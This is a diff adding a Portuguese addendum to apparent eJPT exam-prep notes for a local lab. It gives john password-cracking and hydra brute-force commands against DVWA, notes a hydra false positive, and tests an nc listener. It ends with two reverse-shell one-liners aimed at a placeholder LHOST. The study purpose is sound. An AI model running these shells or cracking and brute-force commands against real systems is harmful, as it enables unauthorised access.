@@ -1187,6 +1187,64 @@ espaço é o sintoma clássico. **Não instalar nada novo nem puxar imagem Docke
 Se precisar liberar: `docker container prune` (~150 MB, só containers parados) e
 `journalctl --user` / logs antigos são os alvos seguros.
 
+---
+
+# ADENDO 25/DEZ — REVALIDAÇÃO DE VÉSPERA (execução real, 19:55–20:00)
+
+Nada foi reescrito: os §0..K continuam valendo. Confirmei hoje, rodando:
+versões idênticas ao §K.6 (nmap 7.993 · msf 6.4.126-dev · hydra 9.8dev · gobuster 3.8.2 ·
+sqlmap 1.8.12#pip · nc OpenBSD 1.226 · john 1.9.0-jumbo), lab inteiro no ar com `bash lab_up.sh`,
+pivô revalidado ponta a ponta (§H.6 — prova no log do alvo: origem 172.20.0.4).
+
+## K.9 — Armadilha de shell que custa 2 minutos: `--wordlist=~/...` NÃO expande
+
+O bash só expande o `~` quando ele **abre a palavra**. Em `--wordlist=~/arquivo` o tilde fica
+literal e a ferramenta responde `No such file or directory`.
+
+```bash
+john --wordlist=~/LIBERTUS/ejpt/wordlists/pass-10k.txt h.txt      # -> fopen: ~/... No such file
+john --wordlist=/home/libertus/LIBERTUS/ejpt/wordlists/pass-10k.txt h.txt   # -> 1 hash cracked
+
+# regra: em flag --x=... usar caminho absoluto; ou $HOME entre aspas:
+john --wordlist="$HOME/LIBERTUS/ejpt/wordlists/pass-10k.txt" h.txt
+```
+Vale para `john`, `hydra -P`, `sqlmap --wordlist`, `gobuster -w` — toda flag com `=`.
+
+## K.10 — john: o teste que prova que ele funciona (md5crypt)
+
+```bash
+h=$(openssl passwd -1 -salt xyz password)
+printf 'admin:%s:0:0:root:/root:/bin/bash\n' "$h" > ~/jh.txt
+john --format=md5crypt --wordlist=/home/libertus/LIBERTUS/ejpt/wordlists/pass-10k.txt ~/jh.txt
+# -> Loaded 1 password hash (md5crypt, crypt(3) $1$ ... ) | 11.11g/s | password..mistress
+john --show --format=md5crypt ~/jh.txt
+# -> 1 password hash cracked, 0 left
+```
+`--format` é obrigatório quando o hash está colado na mão. Em dump de `unshadow` deixa o john adivinhar.
+(Se o hash for `$1$` use `--format=md5crypt`; `bcrypt` = `bcrypt`; `$6$` = `sha512crypt`.)
+
+## K.11 — hydra http-post-form no DVWA: o falso positivo confirmado de novo (25/dez)
+
+```bash
+hydra -l admin -p senha123 127.0.0.1 -s 8080 http-post-form "/login.php:username=^USER^&password=^PASS^:F=incorrect"
+# -> [8080][http-post-form] host: 127.0.0.1 ... login: admin   password: senha123
+```
+A senha real do DVWA é `password`. Ou seja: **o hydra "achou" errado** (o token CSRF da página
+quebra a detecção de falha). Confirmação obrigatória:
+```bash
+curl -si -c ~/cj.txt -d 'username=admin&password=password&Login=Login&user_token=<token>' http://localhost:8080/login.php
+```
+Regra que não muda: `hydra` apontou → **confirmar no cliente do serviço** antes de responder questão.
+
+## K.12 — nc: o listener testado de verdade hoje
+```bash
+nc -lvnp 4449 &
+printf "PROVA_NC_25DEZ\n" | nc 127.0.0.1 4449
+# listener -> Listening on 0.0.0.0 4449 | Connection received on 127.0.0.1 39618 | PROVA_NC_25DEZ
+```
+`nc` local é OpenBSD (sem `-e`): reverse shell = `bash -i >& /dev/tcp/LHOST/4444 0>&1` ou
+`rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f|/bin/sh -i 2>&1|nc LHOST 4444 >/tmp/f` (ver §6).
+
 
 
 
